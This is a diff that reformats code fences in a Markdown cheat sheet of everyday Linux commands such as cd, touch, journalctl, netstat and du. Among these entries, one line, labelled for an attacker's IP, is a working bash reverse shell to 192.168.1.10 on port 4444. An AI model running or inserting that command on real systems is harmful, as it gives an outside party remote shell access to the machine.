@@ -17,16 +17,19 @@ ls -la
 clear
 ```
 # Change directory
-```cd Desktop
+```
+cd Desktop
 ~/Desktop#
 ```
 # Go back directories
-```cd ..
+```
+cd ..
 cd ../../
 cd ../../../
 ```
 # Create a file
-```touch filename.txt
+```
+touch filename.txt
 ~/Desktop
 ls
 filename.txt
@@ -128,16 +131,20 @@ systemctl list-units --type=service
 sudo grep -i 'sudo' /etc/group
 ```
 # Show system logs
-```journalctl
+```
+journalctl
 ```
 # View network connections with detailed information
-```netstat -tulnp
+```
+netstat -tulnp
 ```
 # Start a reverse shell (assuming the attacker’s IP is 192.168.1.10 and port is 4444)
-```bash -i >& /dev/tcp/192.168.1.10/4444 0>&1
+```
+bash -i >& /dev/tcp/192.168.1.10/4444 0>&1
 ```
 # View Disk Usage by Folder
-```du -sh *
+```
+du -sh *
 ```
 # Monitor Log Files in Real-Time
 ```
